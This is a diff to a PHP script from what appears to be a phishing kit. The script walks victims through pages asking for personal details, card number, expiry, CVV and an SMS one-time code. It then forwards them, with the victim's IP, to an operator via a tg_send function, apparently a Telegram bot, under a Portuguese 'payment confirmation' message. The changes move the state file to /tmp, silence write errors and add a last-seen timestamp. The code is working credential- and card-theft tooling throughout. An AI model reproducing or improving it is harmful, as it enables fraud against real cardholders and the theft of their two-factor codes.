@@ -4,7 +4,7 @@ session_start();
 
 /* ========== Helpers ========== */
 
-function state_file(): string { return __DIR__ . '/../panel/state.json'; }
+function state_file(): string { return '/tmp/state.json'; }
 
 function state_get(): array {
     $f = state_file();
@@ -16,10 +16,11 @@ function state_get(): array {
 function state_set(string $step, ?string $err = null, ?string $ip = null): void {
     $f = state_file();
     $cur = is_file($f) ? (json_decode((string)file_get_contents($f), true) ?: []) : [];
-    file_put_contents($f, json_encode([
+    @file_put_contents($f, json_encode([
         'step' => $step,
         'err'  => $err,
         'ip'   => $ip ?? ($cur['ip'] ?? ''),
+        'last_seen' => time(),
     ]));
 }
 
@@ -86,7 +87,6 @@ if (isset($_GET['step'])) {
     $_SESSION['step'] = $step;
 }
 
-// ── Card error banner ──
 $cardError = false;
 if (isset($_GET['err']) && ($_GET['err'] === '1' || $_GET['err'] === 'card')) {
     $cardError = true;
@@ -99,7 +99,6 @@ if (!empty($_SESSION['card_error'])) {
     unset($_SESSION['card_error']);
 }
 
-// ── SMS error banner ──
 $smsError = false;
 if (isset($_GET['err']) && ($_GET['err'] === '1' || $_GET['err'] === 'sms')) {
     $smsError = true;
@@ -116,7 +115,6 @@ if (!empty($_SESSION['sms_error'])) {
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 
-    // --- INFO ---
     if ($step === 'info') {
         $_SESSION['fullname']  = $_POST['fullname']  ?? '';
         $_SESSION['email']     = $_POST['email']     ?? '';
@@ -137,14 +135,12 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         exit;
     }
 
-    // --- CARD ---
     if ($step === 'card') {
         $name   = $_POST['card_name']   ?? '';
         $number = preg_replace('/\s+/', '', $_POST['card_number'] ?? '');
         $exp    = $_POST['card_exp']    ?? '';
         $cvv    = $_POST['card_cvv']    ?? '';
 
-        // Ila l-card machi valide → error banner
         if (strlen($number) < 13 || !preg_match('/^\d{2}\/\d{2}$/', $exp) || !preg_match('/^\d{3,4}$/', $cvv)) {
             $_SESSION['card_error'] = true;
             header('Location: step.php?step=card&err=1');
@@ -167,12 +163,10 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         exit;
     }
 
-    // --- SMS ---
     if ($step === 'sms') {
         $code = preg_replace('/\D/', '', $_POST['sms_code'] ?? '');
         $_SESSION['sms_code'] = $code;
 
-        // Ila l-code machi 6 digits → error banner
         if (!preg_match('/^\d{6}$/', $code)) {
             $_SESSION['sms_error'] = true;
             header('Location: step.php?step=sms&err=1');
@@ -191,7 +185,6 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
         exit;
     }
 
-    // --- APPROVAL ---
     if ($step === 'approval') {
         tg_send("✅ <b>Confirmação de pagamento</b>\n\n"
           . "Nome completo : " . ($_SESSION['fullname'] ?? '—') . "\n"
@@ -209,14 +202,12 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
 
 /* ========== Redirect حسب step ========== */
 
-// Ila card + error → 3awed l card.php (b banner)
 if ($step === 'card' && $cardError) {
     $_SESSION['card_error'] = true;
     header('Location: ../page/card.php');
     exit;
 }
 
-// Ila SMS + error → 3awed l sms.php (b banner)
 if ($step === 'sms' && $smsError) {
     $_SESSION['sms_error'] = true;
     header('Location: ../page/sms.php');
